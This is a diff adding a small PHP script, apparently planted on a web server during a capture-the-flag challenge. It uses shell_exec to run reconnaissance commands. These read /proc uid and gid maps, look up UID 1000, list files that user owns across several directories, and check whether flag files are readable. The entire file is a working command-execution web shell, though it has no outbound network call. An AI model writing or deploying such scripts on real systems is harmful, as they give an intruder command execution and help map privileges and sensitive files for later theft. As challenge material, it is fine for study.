@@ -1,0 +1,32 @@
+<?php
+header("Content-Type: text/plain; charset=UTF-8");
+
+$commands = [
+    "=== MAPA DE USUARIOS ===",
+    "cat /proc/self/uid_map",
+    "cat /proc/self/gid_map",
+    "cat /proc/1/uid_map",
+    "cat /proc/1/gid_map",
+
+    "=== IDENTIDAD UID 1000 ===",
+    "getent passwd 1000",
+    "getent group 1000",
+    "id 1000",
+
+    "=== PROPIETARIOS NUMERICOS ===",
+    "find /var/www /opt /tmp /home -xdev -uid 1000 -ls 2>/dev/null",
+    "find /var/www /opt /tmp /home -xdev -gid 1000 -ls 2>/dev/null",
+
+    "=== PERMISOS DE ACCESO ===",
+    "test -r /flag/flag.txt && echo 'Original legible' || echo 'Original no legible'",
+    "test -r /flag/bbbbbf7beab6cef50e861fdbbe4cc2d4/flag.txt && echo 'Copia legible' || echo 'Copia no legible'"
+];
+
+foreach ($commands as $cmd) {
+    if (strpos($cmd, "===") === 0) {
+        echo "\n$cmd\n";
+    } else {
+        echo shell_exec($cmd . " 2>&1") . "\n";
+    }
+}
+?>
